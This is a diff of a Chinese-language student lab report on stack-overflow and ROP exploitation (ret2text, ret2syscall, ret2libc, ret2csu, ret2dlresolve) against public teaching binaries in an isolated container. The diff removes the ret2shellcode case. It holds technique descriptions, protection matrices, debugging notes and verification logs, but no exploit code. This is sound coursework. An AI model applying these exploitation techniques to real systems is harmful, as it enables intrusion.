 `LD_DEBUG=bindings` 可用于观察动态链接器的绑定过程。调试中可以看到解析器完成目标符号绑定；由于 `system` 返回后进程跳至占位返回地址退出，该输出在部分运行中可能未完整刷盘，因此以布局日志与最终执行结果作为主要验证依据，`LD_DEBUG` 用作辅助调试。
 
-## 11.6 与工具实现的对比
+## 10.6 与工具实现的对比
 
 CTF-wiki 的高级 ROP 页面同时给出了 roputils 和 pwntools 的自动化实现。本实验采用手工构造，原因如下：
 
@@ -970,7 +880,7 @@ CTF-wiki 的高级 ROP 页面同时给出了 roputils 和 pwntools 的自动化�
 
 在已有工具方面，pwntools 的 `Ret2dlresolvePayload` 与 roputils 的 `rop.dl_resolve` 可自动生成所需结构体，使用时需注意目标程序的 RELRO 类型、架构、可读入长度以及对齐要求。
 
-## 11.7 讨论
+## 10.7 讨论
 
 ret2dlresolve 无需泄露 libc 地址，直接利用动态链接器的延迟绑定机制完成目标符号解析。其成立需满足以下条件：
 
@@ -981,14 +891,13 @@ ret2dlresolve 无需泄露 libc 地址，直接利用动态链接器的延迟绑
 
 上述条件在本题靶场中均满足，因此可在无信息泄露的情况下完成利用，但实现过程高度依赖对 ELF 动态链接结构与 glibc 解析流程的掌握。
 
-# 12 防护矩阵与利用条件
+# 11 防护矩阵与利用条件
 
-下表汇总了八个案例在利用过程中所需的控制点、泄露信息、内存属性及对应的保护配置。
+下表汇总了七个案例在利用过程中所需的控制点、泄露信息、内存属性及对应的保护配置。
 
 | 案例 | 需要控制的地址 | 需要泄露的地址 | 依赖的可写/可执行属性 | 关键保护 |
 | --- | --- | --- | --- | --- |
 | ret2text | 返回地址 | 无 | 代码段可执行 | No PIE，NX |
-| ret2shellcode | 返回地址 + buf2 | 无 | buf2 可写可执行 | NX 关闭/数据段 RWE |
 | ret2syscall | 返回地址 | 无 | 静态链接 gadget | No PIE，NX |
 | ret2libc1 | 返回地址 | 无 | GOT/PLT 可解析 | Partial RELRO，NX |
 | ret2libc2 | 返回地址 + buf2 | 无 | bss 可写 | Partial RELRO，NX |
@@ -996,14 +905,14 @@ ret2dlresolve 无需泄露 libc 地址，直接利用动态链接器的延迟绑
 | ret2csu | 返回地址 ×3 | `write` | bss 可写 | ASLR，No PIE，NX |
 | ret2dlresolve | 返回地址 + bss | 无（不泄露 libc） | bss 可写，GOT 可写 | Partial RELRO，NX |
 
-## 12.1 ASLR 与 PIE 的区别
+## 11.1 ASLR 与 PIE 的区别
 
 ASLR 随机化的是进程运行期映射区域的基址（包括栈、堆、mmap 与共享库），PIE 随机化的是可执行文件本身的代码与数据加载基址：
 
 - No PIE + ASLR：可执行文件代码段地址固定，libc 地址随机。ret2text、ret2syscall、ret2libc1 与 ret2libc2 中的程序段地址可直接确定；ret2libc3 与 ret2csu 需要先泄露 libc 地址。
 - PIE + ASLR：可执行文件与 libc 的基址均随机化，使用程序内 gadget 前也需要先泄露代码段地址。本实验靶场均未开启 PIE。
 
-## 12.2 RELRO 与 GOT
+## 11.2 RELRO 与 GOT
 
 Partial RELRO 将 `.dynamic` 等节设为只读，但 GOT 仍保持可写；Full RELRO 在程序启动时解析全部符号并将 GOT 设为只读。本实验靶场均为 Partial RELRO：
 
@@ -1012,51 +921,45 @@ Partial RELRO 将 `.dynamic` 等节设为只读，但 GOT 仍保持可写；Full
 
 在 Full RELRO 环境下，GOT 不可写且关闭了延迟绑定，需改用其他利用路径。
 
-## 12.3 Canary 与 CET
+## 11.3 Canary 与 CET
 
 本实验靶场均未开启 Stack Canary，溢出覆盖返回地址时无需处理栈保护值校验。若目标启用 Canary，通常需先泄露校验值，或改用不经过栈返回地址的控制流劫持方式（如函数指针覆写）。
 
 CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制。`ret2dlresolve` 编译时显式指定 `-fcf-protection=none`，以生成与教程一致的传统 i386 PLT 布局。若运行环境与二进制均启用 IBT，间接跳转目标必须以 `endbr32`/`endbr64` 指令开头，传统 ROP 中的大量 gadget 将无法作为间接跳转目标。
 
-## 12.4 实验完成情况对照
+## 11.4 实验完成情况对照
 
 按课程要求逐项对照如下：
 
 | 要求 | 本实验完成情况 |
 | --- | --- |
-| 复现课堂 4~5 种 ROP | 完成 6 种：ret2text、ret2shellcode、ret2syscall、ret2libc1/2/3 |
+| 复现课堂 4~5 种 ROP | 完成 5 种：ret2text、ret2syscall、ret2libc1/2/3 |
 | 中高级 ROP 任选一题，正文 4 页以上 | 中级 ret2csu 与高级 ret2dlresolve 均已完成，两节正文均达 4 页 |
-| 32 位与 64 位 | 6 个 i386 基础题 + 1 个 amd64 中级题 + 1 个 i386 高级题 |
+| 32 位与 64 位 | 5 个 i386 基础题 + 1 个 amd64 中级题 + 1 个 i386 高级题 |
 | ASLR 泄露 | ret2libc3、ret2csu 均通过运行期地址泄露计算 libc 基址 |
 | 可复现 | 提供 Dockerfile、run.sh、collect_evidence.sh、run_all.py |
 | 完整 Git 记录 | 按题目拆分提交，报告记录源码提交号 |
 | 视频演示 | 另附演示视频 `宋禹彤_202628015059017_ex2A_play.mp4` |
 
-# 13 调试问题与工具对比
+# 12 调试问题与工具对比
 
 本节记录实验过程中遇到的环境差异与调试问题，并对比各类辅助工具的适用范围。
 
-## 13.1 ret2shellcode：RW 与 RWX 的差异
-
-初次运行原版 `ret2shellcode` 时，发送 payload 后程序输出 `bye bye ~` 随即触发 `SIGSEGV`。查看 `/proc/<pid>/maps` 发现 `0x0804a080` 位于 `rw-p` 页，缺少可执行权限。对照 ELF program header 与课件第 27 页的 `checksec` 输出可以确认，当前 ctf-challenges 仓库中的二进制数据段未设置 `PF_X` 标志，而课件对应环境的数据段具备 `RWX` 权限。
-
-本实验通过 `patch_rwx.py` 仅修改对应 `PT_LOAD` 段的 `p_flags`，并保留原二进制作为对照。复现二进制实验时，需要核对目标文件的哈希与 program header 权限。
-
-## 13.2 Apple Silicon 上的 gdb
+## 12.1 Apple Silicon 上的 gdb
 
 在容器内直接运行 `gdb ./ret2text` 会报错 `Couldn't get registers: Input/output error`。排查过程中为容器添加 `--cap-add=SYS_PTRACE --security-opt seccomp=unconfined` 参数，并在 64 位 `level5` 上复测，报错依旧。原因在于 Apple Silicon 平台上的 `linux/amd64` 用户态模拟不支持 `ptrace` 系统调用。
 
 解决办法是改用 qemu-user 内置的 gdbstub。使用过程中需注意：qemu gdbstub 仅接受单个 TCP 连接，不能预先用 `/dev/tcp` 探测端口，否则会占满连接导致 gdb 无法接入。`tools/gdb_qemu.sh` 采用等待 `0.5s` 后直接连接的方式，并根据 ELF 位宽自动选择 `$esp` 或 `$rsp` 查看栈内容。
 
-## 13.3 ret2libc3：输出截断与交互时序
+## 12.2 ret2libc3：输出截断与交互时序
 
 `puts` 按以 `\x00` 结尾的字符串方式输出内存内容，而 GOT 表项为 4 字节，紧随其后的其他表项字节若不含零字节会被一并输出。初次实现使用 `recvline` 读取，导致地址与后续提示混在同一行；改为 `recv(4)` 精确读取 4 字节地址，并配合 `recvuntil` 等待第二次 `Can you find it !?` 提示后再发送第二阶段 payload，解决了读取错位与 qemu 模拟环境下的交互时序问题。
 
-## 13.4 ret2csu：libc 版本与 `execve` 偏移
+## 12.3 ret2csu：libc 版本与 `execve` 偏移
 
 靶场目录附带了 2.23 版本的 libc，而容器实际加载的是 2.31 版本。若直接套用 2.23 的 `execve` 偏移，由泄露的 `write` 地址反推得到的基址与目标地址均会出错。本实验统一以容器内本机 libc 计算偏移，并在脚本中校验 libc 基址页对齐；更换运行环境时，只需将 `LIBC` 指向对应共享库即可。
 
-## 13.5 ret2dlresolve：版本表与对齐
+## 12.4 ret2dlresolve：版本表与对齐
 
 初期沿用教程固定的 `base_stage` 与 `0x080487c2` 运行时，进程在 `ld-linux.so.2` 内部崩溃，原因是重新编译后 `.gnu.version` 的地址变化，导致 `VERSYM[index]` 不再指向 0。改进后的脚本改为动态搜索：
 
@@ -1067,7 +970,7 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 
 调试中还遇到一次对齐条件写错的问题：最初误对 `base` 本身检查 16 字节对齐，导致可用的 `0x0804c828` 被过滤。实际上要求 16 字节对齐的是符号项相对 `.dynsym` 起始地址的偏移 `base + off_sym - dynsym`，修正该条件后即可正确找到可用布局。
 
-## 13.6 工具对比
+## 12.5 工具对比
 
 | 工具/方法 | 本实验用法 | 优点 | 局限 |
 | --- | --- | --- | --- |
@@ -1080,7 +983,7 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 | libc-database/LibcSearcher | 未作为主路径 | 可匹配未知 libc | 数据库/网络依赖，偏移可能不准 |
 | 本地 libc + 偏移 | ret2libc3、ret2csu | 精确、可复现 | 需要知道目标 libc 版本 |
 
-## 13.7 实验范围说明
+## 12.6 实验范围说明
 
 本实验的覆盖边界如下：
 
@@ -1093,13 +996,13 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 
 若将脚本迁移至其他靶场，需根据目标二进制的保护配置与 libc 版本重新调整参数。
 
-# 14 方法论与结论
+# 13 方法论与结论
 
-## 14.1 通用分析流程
+## 13.1 通用分析流程
 
-八道题的分析与构造过程可归纳为五个步骤（图 10）：
+七道题的分析与构造过程可归纳为五个步骤（图 9）：
 
-![图 10　从保护/漏洞到可验证 ROP 链的方法](figures/fig09_methodology.png)
+![图 9　从保护/漏洞到可验证 ROP 链的方法](figures/fig09_methodology.png)
 
 1. **信息收集**：使用 `file`、`checksec`、`readelf -h -l -S -d -r` 确认目标架构、链接方式、保护机制与各段权限。
 2. **定位原语**：通过反汇编与调试确认溢出偏移，检索可用的 gadget、PLT/GOT 表项、可写 `.bss` 区域及字符串。
@@ -1107,7 +1010,7 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 4. **运行验证**：借助 gdbstub 查看关键断点处的寄存器与栈状态，运行 `AUTO=1` 模式并结合 `/proc/<pid>/maps` 交叉核对基址。
 5. **记录归档**：保存调试输出、自动化验证结果与文件哈希，记录环境差异与适用条件。
 
-## 14.2 不同利用手法的对比
+## 13.2 不同利用手法的对比
 
 从各题的演进关系可以看出不同 ROP 手法的适用场景：
 
@@ -1115,18 +1018,18 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 - **ret2csu 与 32 位 ret2libc**：32 位按栈传参，64 位按寄存器传参；当 64 位二进制缺少独立的 `pop rdi/rsi/rdx; ret` 片段时，可利用 `__libc_csu_init` 通用片段一次性控制多寄存器参数。
 - **ret2dlresolve 与 ret2libc3**：两者均在缺少 `system` 的动态链接程序中获取目标函数；ret2libc3 依赖信息泄露加二次溢出，ret2dlresolve 在 Partial RELRO 条件下构造伪造重定位与符号结构，由动态链接器直接解析并调用 `system`。
 
-## 14.3 结论
+## 13.3 结论
 
-本实验在 Ubuntu 20.04 / glibc 2.31 的 `linux/amd64` 容器中完成了全部八个栈溢出与 ROP 案例：
+本实验在 Ubuntu 20.04 / glibc 2.31 的 `linux/amd64` 容器中完成了七个栈溢出与 ROP 案例：
 
-- 六个基础 ROP 案例均完成复现并在 `evidence/verify.json` 中通过自动化校验（`all_passed: true`）。
+- 五个基础 ROP 案例（ret2text、ret2syscall、ret2libc1/2/3）均完成复现并在 `evidence/verify.json` 中通过自动化校验（`all_passed: true`）。
 - 中级 ret2csu 完成了三阶段 `write`/`read`/`execve` 利用链。
 - 高级 ret2dlresolve 在 Partial RELRO 与 glibc 2.31 环境下实现了动态布局搜索与伪造符号解析。
 - 全部脚本通过 `tools/run_all.py` 统一验证，反汇编、保护矩阵、调试记录、运行日志与文件哈希均已归档。
 
-环境与调试方面的实践结果表明：在 Apple Silicon 宿主机运行 `linux/amd64` 容器时，可通过 qemu-user gdbstub 替代原生 `ptrace` 完成断点与寄存器调试；在复现历史靶场时，需要通过 ELF program header 核对段权限，确认 `ret2shellcode` 数据段是否具备执行权限。
+环境与调试方面的实践结果表明：在 Apple Silicon 宿主机运行 `linux/amd64` 容器时，可通过 qemu-user gdbstub 替代原生 `ptrace` 完成断点与寄存器调试；在 glibc 2.31 下复现 ret2dlresolve 时，需要结合 `.gnu.version` 符号版本表动态搜索满足对齐与 `version=NULL` 条件的布局。
 
-## 14.4 实验边界与合规说明
+## 13.4 实验边界与合规说明
 
 本实验所有操作均在本地隔离容器内针对公开教学靶场完成，仅用于课程学习与系统安全机制分析。堆利用、远程网络利用及 PIE/Canary 绕过等内容超出本实验范围。
 
@@ -1139,8 +1042,6 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 | 文件 | SHA-256（前 16 位） |
 | --- | --- |
 | `targets/ret2text` | `edf54bc12bb24c98` |
-| `targets/ret2shellcode` | `ef0b9645c0c5609d` |
-| `targets/ret2shellcode_rwx` | `2815c4e76c071578` |
 | `targets/ret2syscall` | `d0886c2165237b99` |
 | `targets/ret2libc1` | `c5603c89e49279a6` |
 | `targets/ret2libc2` | `dbad0d8698945060` |
@@ -1152,8 +1053,6 @@ CET（IBT/SHSTK）属于硬件与编译器协同提供的控制流保护机制�
 
 ```text
 ret2text        i386  NX on   No PIE  Partial RELRO  No canary
-ret2shellcode   i386  NX off  No PIE  Partial RELRO  No canary  (原始数据段 RW)
-ret2shellcode_rwx i386 NX off No PIE  Partial RELRO  No canary  (数据段 RWE)
 ret2syscall     i386  NX on   No PIE  Partial RELRO  No canary  (static)
 ret2libc1       i386  NX on   No PIE  Partial RELRO  No canary
 ret2libc2       i386  NX on   No PIE  Partial RELRO  No canary
@@ -1171,7 +1070,6 @@ main_partial_relro_32 i386 NX on No PIE Partial RELRO No canary
   "all_passed": true,
   "cases": [
     {"name": "ret2text", "returncode": 0, "passed": true},
-    {"name": "ret2shellcode", "returncode": 0, "passed": true},
     {"name": "ret2syscall", "returncode": 0, "passed": true},
     {"name": "ret2libc1", "returncode": 0, "passed": true},
     {"name": "ret2libc2", "returncode": 0, "passed": true},
@@ -1242,10 +1140,10 @@ PWNED_ret2dlresolve
 宋禹彤_202628015059017_ex2A_src/
 ├── docker/{Dockerfile,run.sh,requirements.txt}
 ├── targets/{靶场二进制, 源码, Makefile, README.md, fetch_targets.sh}
-├── basic/{ret2text,ret2shellcode,ret2syscall,ret2libc1,ret2libc2,ret2libc3}/exploit.py
+├── basic/{ret2text,ret2syscall,ret2libc1,ret2libc2,ret2libc3}/exploit.py
 ├── medium/ret2csu/exploit.py
 ├── advanced/ret2dlresolve/exploit.py
-├── tools/{gdb_qemu.sh,patch_rwx.py,checksec_all.sh,collect_evidence.sh,run_all.py}
+├── tools/{gdb_qemu.sh,checksec_all.sh,collect_evidence.sh,run_all.py}
 ├── evidence/{checksec,disasm,gdb,runs,hashes.txt,verify.json}
 └── report/{report.md,report.css,build_report.py,figures/}
 ```
@@ -1273,21 +1171,6 @@ tools/gdb_qemu.sh targets/ret2text 0x80486ae
 tools/gdb_qemu.sh targets/level5 0x40057f
 ```
 
-## C.3 报告构建
-
-报告源文件是 `report/report.md`，插图由 `report/figures/make_figures.py` 生成，构建脚本是 `report/build_report.py`：
-
-```bash
-cd report
-python3 -m venv .venv-report
-. .venv-report/bin/activate
-pip install weasyprint python-docx pyyaml
-python3 figures/make_figures.py
-python3 build_report.py
-```
-
-在 macOS 上，WeasyPrint 需要将 Homebrew 的库路径加入 `DYLD_FALLBACK_LIBRARY_PATH`，构建脚本会自动设置。生成的 PDF 与 DOCX 输出至 `EX2A` 目录。
-
 # 附录 D　参考资料
 
 1. 《软件与系统安全》实验 2 讲解，2026，课件第 4–75 页、第 115 页。
@@ -1301,17 +1184,3 @@ python3 build_report.py
 9. libc-database：https://github.com/niklasb/libc-database
 10. Nightmare ROP：https://guyinatuxedo.github.io/rop.html
 11. ired.team，ret2libc：https://www.ired.team/offensive-security/code-injection-process-injection/binary-exploitation/return-to-libc-ret2libc
-
-# 附录 E　提交说明
-
-最终提交的 ZIP 结构：
-
-```text
-宋禹彤_202628015059017_EX2A/
-├── 宋禹彤_202628015059017_ex2A_src/        # 源码 + Git 历史 + 证据 + 报告源文件
-├── 宋禹彤_202628015059017_ex2A_report.pdf
-├── 宋禹彤_202628015059017_ex2A_report.docx
-└── 宋禹彤_202628015059017_ex2A_play.mp4    # 演示视频
-```
-
-压缩包采用无加密 ZIP 格式；`package.sh` 用于校验所需文件完整性、排除构建缓存、执行 `zip -r -X` 打包并计算 SHA-256 摘要。
